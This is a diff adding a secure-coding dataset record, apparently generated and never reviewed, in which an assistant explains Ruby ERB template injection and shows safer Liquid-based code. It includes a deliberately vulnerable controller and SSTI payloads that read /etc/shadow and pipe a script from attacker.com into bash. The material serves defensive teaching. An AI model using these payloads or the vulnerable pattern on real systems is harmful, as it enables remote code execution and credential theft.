@@ -1,0 +1,64 @@
+{
+  "id": "v2-upgraded-20260126200447243761",
+  "metadata": {
+    "lang": "ruby",
+    "category": "injection",
+    "subcategory": "mixed",
+    "technique": "Server-Side Template Injection (SSTI)",
+    "owasp_2021": "A03:2021-Injection",
+    "cwe": "CWE-94",
+    "severity": "CRITICAL",
+    "complexity": "advanced",
+    "created": "2025-01-10",
+    "validated": false,
+    "grounding_tier": "T1",
+    "grounding_source": "CVE-2023-22527",
+    "grounding_source_type": "cve_nvd",
+    "owasp_llm_2025": "LLM01: Prompt Injection",
+    "owasp_2021_original": "A03:2021-Injection",
+    "upgraded_to_v3": "2026-01-26",
+    "id_regenerated": true,
+    "original_id": "mixed-000010",
+    "source_dataset": "v2-upgraded"
+  },
+  "context": {
+    "real_world_incident": "Atlassian Confluence SSTI RCE (CVE-2023-22527)",
+    "impact": "Remote code execution affecting 10,000+ internet-facing Confluence servers, allowing complete server takeover",
+    "attack_vector": "Attackers inject malicious template expressions through user-controllable fields that get processed by template engines without sanitization",
+    "business_impact": "Complete system compromise, data exfiltration, ransomware deployment, lateral movement within corporate networks",
+    "cve": "CVE-2023-22527",
+    "year": 2024
+  },
+  "conversations": [
+    {
+      "turn": 1,
+      "from": "human",
+      "value": "I'm building a Ruby on Rails app that lets users customize email templates. Is it safe to use ERB with user input?"
+    },
+    {
+      "turn": 2,
+      "from": "assistant",
+      "value": "Using ERB directly with user input is extremely dangerous and can lead to Server-Side Template Injection (SSTI), which allows attackers to execute arbitrary code on your server. This was the root cause of critical vulnerabilities like CVE-2023-22527 in Atlassian Confluence.\n\n**VULNERABLE CODE**:\n\n```ruby\n# app/controllers/email_templates_controller.rb\nclass EmailTemplatesController < ApplicationController\n  def preview\n    # DANGEROUS: User input directly rendered as ERB template\n    template_content = params[:template]\n    user_name = params[:user_name]\n    \n    # This allows arbitrary Ruby code execution!\n    erb_template = ERB.new(template_content)\n    @preview = erb_template.result(binding)\n    \n    render :preview\n  end\n  \n  def send_email\n    template = params[:email_body]\n    recipient = params[:recipient]\n    \n    # DANGEROUS: Direct ERB rendering of user content\n    rendered_body = ERB.new(template).result(binding)\n    \n    UserMailer.custom_email(recipient, rendered_body).deliver_now\n  end\nend\n```\n\n**Attack Payload**:\n```text\n<%= system('cat /etc/passwd') %>\n<%= `whoami` %>\n<%= File.read('/etc/shadow') %>\n<%= IO.popen('curl http://attacker.com/shell.sh | bash').read %>\n```\n\n**Why This Is Dangerous**:\n- ERB templates can execute arbitrary Ruby code via `<%= %>` tags\n- The `binding` method exposes the entire execution context to the template\n- Attackers can read files, execute system commands, and establish reverse shells\n- No input validation means any template syntax is processed\n\n**SECURE VERSION**:\n\n```ruby\n# app/controllers/email_templates_controller.rb\nclass EmailTemplatesController < ApplicationController\n  # Safe placeholder pattern - only specific variables allowed\n  ALLOWED_PLACEHOLDERS = %w[user_name company_name order_id date].freeze\n  PLACEHOLDER_REGEX = /\\{\\{([a-z_]+)\\}\\}/\n  \n  def preview\n    template_content = params[:template]\n    \n    # Validate template doesn't contain ERB or dangerous patterns\n    unless safe_template?(template_content)\n      render json: { error: 'Invalid template syntax' }, status: :bad_request\n      return\n    end\n    \n    # Use safe variable substitution instead of ERB\n    placeholder_values = {\n      'user_name' => sanitize_value(params[:user_name]),\n      'company_name' => sanitize_value(params[:company_name]),\n      'order_id' => sanitize_value(params[:order_id]),\n      'date' => Time.current.strftime('%B %d, %Y')\n    }\n    \n    @preview = safe_render_template(template_content, placeholder_values)\n    render :preview\n  end\n  \n  private\n  \n  def safe_template?(content)\n    # Block ERB syntax entirely\n    return false if content.match?(/<%.+%>/)\n    return false if content.match?(/\\{\\{.*(system|exec|eval|`|IO\\.|File\\.).*\\}\\}/i)\n    \n    # Only allow whitelisted placeholders\n    placeholders = content.scan(PLACEHOLDER_REGEX).flatten\n    placeholders.all? { |p| ALLOWED_PLACEHOLDERS.include?(p) }\n  end\n  \n  def safe_render_template(template, values)\n    result = template.dup\n    values.each do |key, value|\n      result.gsub!(\"{{#{key}}}\", ERB::Util.html_escape(value.to_s))\n    end\n    result\n  end\n  \n  def sanitize_value(value)\n    return '' if value.nil?\n    value.to_s.gsub(/[<>\"'&]/, '')\n  end\nend\n```\n\n**Key Security Controls**:\n- **No ERB with user input**: Uses simple string substitution instead of template engines\n- **Whitelist placeholders**: Only predefined variable names are allowed\n- **Pattern blocking**: Explicitly blocks ERB syntax and dangerous method calls\n- **Output encoding**: All substituted values are HTML-escaped"
+    },
+    {
+      "turn": 3,
+      "from": "human",
+      "value": "What if I need more complex templates with conditionals and loops? How can I safely support that?"
+    },
+    {
+      "turn": 4,
+      "from": "assistant",
+      "value": "For complex templates with conditionals and loops, you need a sandboxed template engine that's specifically designed to be safe with untrusted input. Liquid (created by Shopify) is the gold standard for this in Ruby applications.\n\n**PRODUCTION PATTERN**:\n\n```ruby\n# Gemfile\n# gem 'liquid', '~> 5.4'\n\n# app/services/secure_template_service.rb\nclass SecureTemplateService\n  class TemplateSecurityError < StandardError; end\n  \n  # Whitelist of allowed filters and tags\n  ALLOWED_FILTERS = %w[escape capitalize upcase downcase truncate date size first last].freeze\n  MAX_TEMPLATE_SIZE = 50_000 # 50KB max template size\n  MAX_RENDER_TIME = 5 # seconds\n  MAX_ITERATIONS = 1000 # prevent infinite loops\n  \n  def initialize(template_content, context_data)\n    @template_content = template_content\n    @context_data = sanitize_context(context_data)\n    @audit_logger = Rails.logger\n  end\n  \n  def render\n    validate_template!\n    \n    # Configure Liquid with strict security settings\n    template = Liquid::Template.parse(\n      @template_content,\n      error_mode: :strict,\n      line_numbers: true\n    )\n    \n    # Set resource limits to prevent DoS\n    template.resource_limits.render_length_limit = 100_000\n    template.resource_limits.render_score_limit = 10_000\n    template.resource_limits.assign_score_limit = 1_000\n    \n    # Render with timeout protection\n    result = nil\n    Timeout.timeout(MAX_RENDER_TIME) do\n      result = template.render(\n        @context_data,\n        { strict_variables: true, strict_filters: true }\n      )\n    end\n    \n    log_render_success\n    result\n    \n  rescue Liquid::SyntaxError => e\n    log_security_event('syntax_error', e.message)\n    raise TemplateSecurityError, \"Invalid template syntax\"\n  rescue Timeout::Error\n    log_security_event('timeout', 'Template render timeout')\n    raise TemplateSecurityError, \"Template rendering timeout\"\n  rescue Liquid::Error => e\n    log_security_event('liquid_error', e.message)\n    raise TemplateSecurityError, \"Template error\"\n  end\n  \n  private\n  \n  def validate_template!\n    if @template_content.bytesize > MAX_TEMPLATE_SIZE\n      log_security_event('size_exceeded', @template_content.bytesize)\n      raise TemplateSecurityError, \"Template too large\"\n    end\n    \n    # Block any ERB/Ruby code that might have slipped in\n    dangerous_patterns = [\n      /<%.+%>/,\n      /\\{\\{.*(system|exec|eval|spawn|fork).*\\}\\}/i,\n      /\\{%.*(include|render).*%\\}/i,  # Block file inclusion\n      /__send__|instance_eval|class_eval/i\n    ]\n    \n    dangerous_patterns.each do |pattern|\n      if @template_content.match?(pattern)\n        log_security_event('dangerous_pattern', pattern.to_s)\n        raise TemplateSecurityError, \"Forbidden template pattern detected\"\n      end\n    end\n  end\n  \n  def sanitize_context(data)\n    # Deep sanitize all context data\n    case data\n    when Hash\n      data.transform_keys(&:to_s).transform_values { |v| sanitize_context(v) }\n    when Array\n      data.map { |v| sanitize_context(v) }\n    when String\n      # Limit string length and remove null bytes\n      data.gsub(/\\x00/, '')[0, 10_000]\n    when Numeric, TrueClass, FalseClass, NilClass\n      data\n    else\n      data.to_s[0, 10_000]\n    end\n  end\n  \n  def log_security_event(event_type, details)\n    @audit_logger.warn(\n      \"[TEMPLATE_SECURITY] event=#{event_type} \" \\\n      \"details=#{details.to_s[0, 200]} \" \\\n      \"ip=#{Current.ip_address} \" \\\n      \"user_id=#{Current.user&.id}\"\n    )\n  end\n  \n  def log_render_success\n    @audit_logger.info(\n      \"[TEMPLATE_RENDER] success=true \" \\\n      \"size=#{@template_content.bytesize} \" \\\n      \"user_id=#{Current.user&.id}\"\n    )\n  end\nend\n\n# app/controllers/email_templates_controller.rb\nclass EmailTemplatesController < ApplicationController\n  before_action :authenticate_user!\n  before_action :rate_limit_templates\n  \n  def preview\n    template_content = params[:template]\n    context_data = build_safe_context\n    \n    service = SecureTemplateService.new(template_content, context_data)\n    @preview = service.render\n    \n    render :preview\n    \n  rescue SecureTemplateService::TemplateSecurityError => e\n    render json: { error: e.message }, status: :unprocessable_entity\n  end\n  \n  private\n  \n  def build_safe_context\n    # Only expose safe, pre-defined variables\n    {\n      'user' => {\n        'name' => current_user.name,\n        'email' => current_user.email\n      },\n      'company' => {\n        'name' => current_user.company.name,\n        'address' => current_user.company.address\n      },\n      'items' => current_user.recent_orders.map do |order|\n        { 'name' => order.item_name, 'price' => order.price }\n      end,\n      'current_date' => Time.current.strftime('%B %d, %Y')\n    }\n  end\n  \n  def rate_limit_templates\n    key = \"template_render:#{current_user.id}\"\n    count = Rails.cache.increment(key, 1, expires_in: 1.hour)\n    \n    if count > 100\n      render json: { error: 'Rate limit exceeded' }, status: :too_many_requests\n    end\n  end\nend\n```\n\n**Defense in Depth Layers**:\n\n1. **Sandboxed Template Engine**:\n```ruby\n# Liquid is sandboxed by design - no arbitrary code execution\ntemplate = Liquid::Template.parse(user_input)\ntemplate.render(safe_context)  # Can't call system methods\n```\n\n2. **Resource Limits**:\n```ruby\n# Prevent DoS via expensive templates\ntemplate.resource_limits.render_length_limit = 100_000\ntemplate.resource_limits.render_score_limit = 10_000\n```\n\n3. **Custom Filter Restrictions**:\n```ruby\n# config/initializers/liquid_security.rb\nmodule Liquid\n  # Remove potentially dangerous filters\n  Template.register_filter(SafeFilters)\n  \n  # Block custom tag registration from templates\n  class Template\n    def self.register_tag(name, klass)\n      raise SecurityError, \"Dynamic tag registration blocked\"\n    end\n  end\nend\n```\n\n**Additional Protections**:\n- **Audit logging**: All template renders logged with user context for forensics\n- **Rate limiting**: Prevent abuse via excessive template rendering\n- **Timeout protection**: Kill long-running renders that might indicate DoS attempts\n- **Input size limits**: Reject oversized templates before processing\n- **Context sanitization**: Never expose ActiveRecord objects directly to templates\n- **Strict mode**: Fail on undefined variables/filters rather than silently continuing"
+    }
+  ],
+  "validation": {
+    "syntax_check": "not_tested",
+    "security_review": "not_reviewed",
+    "code_execution": "not_tested",
+    "encoding_check": "not_tested",
+    "duplication_check": "not_tested",
+    "reviewed_by": "automated-generator",
+    "review_date": "2025-01-10",
+    "issues": []
+  }
+}
